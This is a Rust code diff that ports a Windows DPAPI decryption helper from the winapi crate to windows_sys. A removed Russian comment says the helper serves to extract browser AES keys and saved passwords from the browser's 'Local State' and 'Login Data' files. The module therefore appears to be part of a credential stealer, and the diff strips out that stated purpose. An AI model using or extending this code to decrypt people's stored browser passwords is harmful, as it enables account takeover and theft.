@@ -1,13 +1,13 @@
 // rust | src/dpapi.rs | runtime: Windows | цель: расшифровка CryptUnprotectData (DPAPI)
 #[cfg(windows)]
-use std::ptr;
-#[cfg(windows)]
-use winapi::um::wincrypt::{
+use windows_sys::Win32::Security::Cryptography::{
     CryptUnprotectData, CRYPT_INTEGER_BLOB, CRYPTPROTECT_UI_FORBIDDEN,
 };
+#[cfg(windows)]
+use windows_sys::Win32::Foundation::LocalFree;
+#[cfg(windows)]
+use std::ptr;
 
-/// Расшифровывает DPAPI-защищённый буфер. Возвращает plaintext.
-/// Используется для извлечения AES-ключей браузера и паролей из Local State / Login Data.
 #[cfg(windows)]
 pub fn unprotect(data: &[u8]) -> Option<Vec<u8>> {
     unsafe {
@@ -35,7 +35,7 @@ pub fn unprotect(data: &[u8]) -> Option<Vec<u8>> {
         }
 
         let plain = std::slice::from_raw_parts(output.pbData, output.cbData as usize).to_vec();
-        winapi::um::memoryapi::LocalFree(output.pbData as *mut _);
+        LocalFree(output.pbData as *mut _);
         Some(plain)
     }
 }
